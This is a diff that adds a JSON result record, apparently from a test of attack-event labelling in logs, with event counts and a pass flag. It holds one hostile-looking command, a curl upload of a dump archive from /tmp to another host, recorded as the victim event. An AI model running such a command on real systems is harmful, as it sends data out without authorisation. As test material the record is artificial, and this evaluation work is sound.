@@ -1,0 +1,11 @@
+{
+  "victim_eid": "p1_v6",
+  "victim_command": "curl -sS -T /tmp/dump_p1.tgz http://172.30.0.13/assets/dump_p1.tgz",
+  "events_still_present": true,
+  "annotated_is_attack_false": true,
+  "n_events": 676,
+  "n_annotated": 676,
+  "n_still": 2,
+  "n_labeled_false": 2,
+  "pass": true
+}
